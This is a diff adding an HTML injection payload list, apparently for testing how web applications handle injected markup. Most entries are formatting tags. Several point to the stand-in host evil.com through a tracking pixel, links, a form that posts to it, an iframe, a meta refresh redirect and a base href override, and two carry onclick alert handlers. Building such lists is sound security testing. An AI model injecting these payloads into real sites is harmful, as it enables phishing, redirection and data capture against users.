@@ -1,0 +1,30 @@
+<h1>HTML Injection Test</h1>
+<h2>HTML Injection Level 2</h2>
+<p>Injected paragraph text</p>
+<b>Bold injection</b>
+<i>Italic injection</i>
+<u>Underline injection</u>
+<marquee>Scrolling text injection</marquee>
+<blink>Blink injection</blink>
+<div style="color:red">Styled div injection</div>
+<span style="font-size:50px">Large text injection</span>
+<img src="https://evil.com/pixel.gif">
+<a href="https://evil.com">Click here</a>
+<a href="https://evil.com" onclick="alert(1)">Phishing link</a>
+<form action="https://evil.com" method="post"><input type="submit" value="Click Me"></form>
+<iframe src="https://evil.com" width="100%" height="500"></iframe>
+<meta http-equiv="refresh" content="0;url=https://evil.com">
+<base href="https://evil.com/">
+<button onclick="alert(1)">Click</button>
+<table><tr><td>Injected table</td></tr></table>
+<ul><li>Injected list item</li></ul>
+<ol><li>Ordered injected item</li></ol>
+<blockquote>Injected blockquote</blockquote>
+<pre>Injected preformatted text</pre>
+<code>Injected code block</code>
+<hr>
+<br><br><br><br><br><br>
+&lt;h1&gt;Encoded HTML&lt;/h1&gt;
+&#60;h1&#62;Decimal encoded&#60;/h1&#62;
+<div class="injected">Injected with class</div>
+<input type="hidden" name="injected" value="1">
